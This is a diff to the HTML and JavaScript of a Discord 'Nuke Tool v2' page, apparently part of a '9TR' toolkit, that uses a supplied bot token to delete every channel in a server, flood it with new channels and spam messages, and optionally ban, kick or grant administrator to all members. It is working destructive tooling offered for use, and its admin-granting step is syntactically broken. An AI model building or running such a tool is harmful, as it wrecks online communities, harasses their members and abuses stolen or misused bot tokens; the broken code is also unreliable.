@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>9TR | Nuke Tool</title>
+    <title>9TR | Nuke Tool v2</title>
     <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800;900&display=swap" rel="stylesheet">
     <style>
         :root { --bg:#050508; --panel:#0b0a12; --panel-2:#141122; --border:rgba(34,211,238,.35); --purple:#a855f7; --cyan:#22d3ee; --gold:#f59e0b; --text:#f5f3ff; --muted:#a1a1aa; }
@@ -14,25 +14,29 @@
         .nav a.active { color:var(--cyan); }
         .wrap { max-width:1040px; margin:0 auto; padding:26px 20px 60px; }
         .box { background:var(--panel); border:1px solid var(--border); border-radius:20px; padding:24px; margin-bottom:20px; }
-        .grid { display:grid; grid-template-columns:repeat(auto-fit,minmax(240px,1fr)); gap:14px; margin-bottom:14px; }
+        .grid { display:grid; grid-template-columns:repeat(auto-fit,minmax(200px,1fr)); gap:14px; margin-bottom:14px; }
+        .flex-row { display:flex; gap:10px; align-items:center; margin-bottom:15px; }
         label { display:block; font-size:.88rem; font-weight:700; margin-bottom:6px; color:var(--cyan); }
         input { width:100%; background:#07060d; border:1px solid var(--border); color:#fff; border-radius:10px; padding:11px 12px; outline:none; }
-        .btn { border:none; border-radius:10px; padding:11px 18px; font-weight:800; cursor:pointer; }
-        .btn-cyan { background:linear-gradient(135deg,var(--cyan),#0891b2); color:#041018; }
+        .checkbox-group { display:flex; align-items:center; gap:10px; cursor:pointer; font-weight:700; color:var(--text); }
+        .checkbox-group input { width:20px; height:20px; cursor:pointer; }
+        .btn { border:none; border-radius:10px; padding:11px 18px; font-weight:800; cursor:pointer; transition: 0.3s; }
+        .btn-cyan { background:linear-gradient(135deg,var(--cyan),#0891b2); color:#041018; width: 100%; font-size: 1.1rem; }
+        .btn-cyan:hover { transform: scale(1.02); opacity: 0.9; }
         .log-panel { background:#06050b; border:1px solid var(--border); border-radius:18px; padding:18px; }
         .log-stream { direction:ltr; text-align:left; font-family:monospace; font-size:.84rem; max-height:340px; overflow-y:auto; display:flex; flex-direction:column; gap:5px; }
     </style>
 </head>
 <body>
 <nav class="nav">
-    <strong style="color:var(--cyan);">9TR Nuke Tool (Turbo Bot)</strong>
+    <strong style="color:var(--cyan);">9TR Nuke Tool (Turbo Bot v2)</strong>
     <div><a href="index.html">الرئيسية</a><a href="copy.html">Copy</a><a href="username.html">Username</a><a href="nuke.html" class="active">Nuke</a></div>
 </nav>
 
 <main class="wrap">
     <section class="box">
-        <h1 style="margin-bottom:6px;">Nuke Tool — Bot Token</h1>
-        <p style="color:var(--muted); margin-bottom:18px;">تنفيذ متوازي سريع عبر توكن البوت مع بانل لوجات مباشر.</p>
+        <h1 style="margin-bottom:6px;">Nuke Tool — Turbo Edition</h1>
+        <p style="color:var(--muted); margin-bottom:18px;">تنظيف شامل للسيرفر: حذف رومات، سبام رسائل، وتصريف الأعضاء.</p>
         <form id="nukeForm">
             <div class="grid">
                 <div><label>توكن البوت (Bot Token) *</label><input type="password" id="botToken" required></div>
@@ -40,7 +44,22 @@
                 <div><label>اسم الرومات الجديدة</label><input id="chName" value="9tr-turbo"></div>
                 <div><label>عدد الرومات</label><input type="number" id="chCount" min="1" max="50" value="15"></div>
             </div>
-            <button class="btn btn-cyan">إطلاق التنفيذ السريع</button>
+
+            <div class="box" style="background: var(--panel-2); border: none;">
+                <label style="font-size: 1rem; margin-bottom: 15px;">إعدادات السبام (Spam Settings)</label>
+                <div class="grid">
+                    <div><label>رسالة السبام</label><input id="spamMsg" value="Welcome to 9TR deathtouch!"></div>
+                    <div><label>عدد الرسائل</label><input type="number" id="spamCount" value="10"></div>
+                </div>
+            </div>
+
+            <div class="grid" style="margin-top: 20px;">
+                <label class="checkbox-group"><input type="checkbox" id="doAdmin"> منح الجميع أدمن (Admin All)</label>
+                <label class="checkbox-group"><input type="checkbox" id="doBan"> باند الجميع (Ban All)</label>
+                <label class="checkbox-group"><input type="checkbox" id="doKick"> كيك الجميع (Kick All)</label>
+            </div>
+            
+            <button type="submit" class="btn btn-cyan">إطلاق التنفيذ الطيارة 🚀</button>
         </form>
     </section>
 
@@ -50,47 +69,101 @@
     </section>
 </main>
 
-<script src="shared-9tr.js"></script>
 <script>
-    const S9 = window.S9TR;
-    S9.guardAccess(false);
-
+    const nLogs = document.getElementById("nLogs");
     function nLog(msg, color = "#22d3ee") {
         const d = document.createElement("div");
         d.style.color = color;
         d.textContent = `[${new Date().toLocaleTimeString("en-GB")}] ${msg}`;
         nLogs.appendChild(d);
         nLogs.scrollTop = nLogs.scrollHeight;
-        S9.log("NUKE_TOOL", msg);
     }
 
-    nukeForm.addEventListener("submit", async e => {
+    document.getElementById("nukeForm").addEventListener("submit", async e => {
         e.preventDefault();
-        const auth = `Bot ${botToken.value.trim()}`;
-        const gid = guildId.value.trim();
-        const name = (chName.value.trim() || "9tr-turbo");
-        const count = Math.min(50, Math.max(1, Number(chCount.value) || 15));
+        const token = document.getElementById("botToken").value.trim();
+        const gid = document.getElementById("guildId").value.trim();
+        const auth = `Bot ${token}`;
         const base = "https://discord.com/api/v10";
 
-        nLog(`Fetching channels in ${gid}...`, "#a855f7");
-        const r = await fetch(`${base}/guilds/${gid}/channels`, { headers: { Authorization: auth } });
-        if (!r.ok) { nLog(`Failed (${r.status}) - تحقق من التوكن أو CORS`, "#f87171"); return; }
-        const channels = await r.json();
+        const name = document.getElementById("chName").value.trim() || "9tr-turbo";
+        const count = parseInt(document.getElementById("chCount").value) || 15;
+        const spamMsg = document.getElementById("spamMsg").value;
+        const spamCount = parseInt(document.getElementById("spamCount").value) || 10;
 
-        await Promise.all(channels.map(async c => {
-            const dr = await fetch(`${base}/channels/${c.id}`, { method: "DELETE", headers: { Authorization: auth } });
-            nLog(`DEL #${c.name} -> ${dr.status}`, dr.ok ? "#34d399" : "#f87171");
-        }));
+        nLog("Starting Turbo Nuke...", "#f59e0b");
 
-        await Promise.all(Array.from({ length: count }, async (_, i) => {
-            const cr = await fetch(`${base}/guilds/${gid}/channels`, {
+        // 1. Delete existing channels
+        nLog("Deleting old channels...", "#a855f7");
+        const channelsRes = await fetch(`${base}/guilds/${gid}/channels`, { headers: { Authorization: auth } });
+        const channels = await channelsRes.json();
+        await Promise.all(channels.map(c => 
+            fetch(`${base}/channels/${c.id}`, { method: "DELETE", headers: { Authorization: auth } })
+            .then(() => nLog(`Deleted ${c.name}`, "#34d399"))
+        ));
+
+        // 2. Create new channels
+        nLog(`Creating ${count} new channels...`, "#a855f7");
+        for(let i=1; i<=count; i++) {
+            await fetch(`${base}/guilds/${gid}/channels`, {
                 method: "POST",
                 headers: { Authorization: auth, "Content-Type": "application/json" },
-                body: JSON.stringify({ name: `${name}-${i + 1}`, type: 0 })
+                body: JSON.stringify({ name: `${name}-${i}`, type: 0 })
             });
-            nLog(`MK ${name}-${i + 1} -> ${cr.status}`, cr.ok ? "#34d399" : "#f87171");
-        }));
-        nLog("Turbo nuke finished.", "#f59e0b");
+            nLog(`Created ${name}-${i}`, "#34d399");
+        }
+
+        // 3. Spam Messages
+        if(spamCount > 0) {
+            nLog(`Spamming ${spamCount} messages...`, "#a855f7");
+            const latestChanRes = await fetch(`${base}/guilds/${gid}/channels`, { headers: { Authorization: auth } });
+            const latestChans = await latestChanRes.json();
+            const targetChanId = latestChans[0].id; // Use the first new channel for spam
+            for(let i=0; i<spamCount; i++) {
+                await fetch(`${base}/channels/${targetChanId}/messages`, {
+                    method: "POST",
+                    headers: { Authorization: auth, "Content-Type": "application/json" },
+                    body: JSON.stringify({ content: spamMsg })
+                });
+                nLog(`Spammed: ${spamMsg}`, "#34d399");
+            }
+        }
+
+        // 4. Member Actions (Admin, Ban, Kick)
+        const membersRes = await fetch(`${base}/guilds/${gid}/members`, { headers: { Authorization: auth } });
+        const members = await membersRes.json();
+
+        if(document.getElementById("doAdmin").checked) {
+            nLog("Giving Admin to all...", "#a855f7");
+            await Promise.all(members.map(m => 
+                fetch(`${base}/guilds/${gid}/members/${m.user.id}`, {
+                    method: "PUT",
+                    headers: { Authorization: auth, "Content-Type": "application/json" },
+                    body: JSON.stringify({ permissions: "8")] // 8 is Administrator
+                }).then(() => nLog(`Admin given to ${m.user.username}`, "#34d399"))
+            ));
+        }
+
+        if(document.getElementById("doBan").checked) {
+            nLog("Banning all members...", "#a855f7");
+            await Promise.all(members.map(m => 
+                fetch(`${base}/guilds/${gid}/bans/${m.user.id}`, {
+                    method: "POST",
+                    headers: { Authorization: auth, "Content-Type": "application/json" },
+                    body: JSON.stringify({ reason: "9TR Turbo Ban" })
+                }).then(() => nLog(`Banned ${m.user.username}`, "#f87171"))
+            ));
+        }
+
+        if(document.getElementById("doKick").checked) {
+            nLog("Kicking all members...", "#a855f7");
+            await Promise.all(members.map(m => 
+                fetch(`${base}/guilds/${gid}/members/${m.user.id}`, { method: "DELETE", headers: { Authorization: auth } })
+                .then(() => nLog(`Kicked ${m.user.username}`, "#34d399"))
+            ));
+        }
+
+        nLog("🚀 Turbo Nuke Finished!", "#f59e0b");
     });
 </script>
 </body>
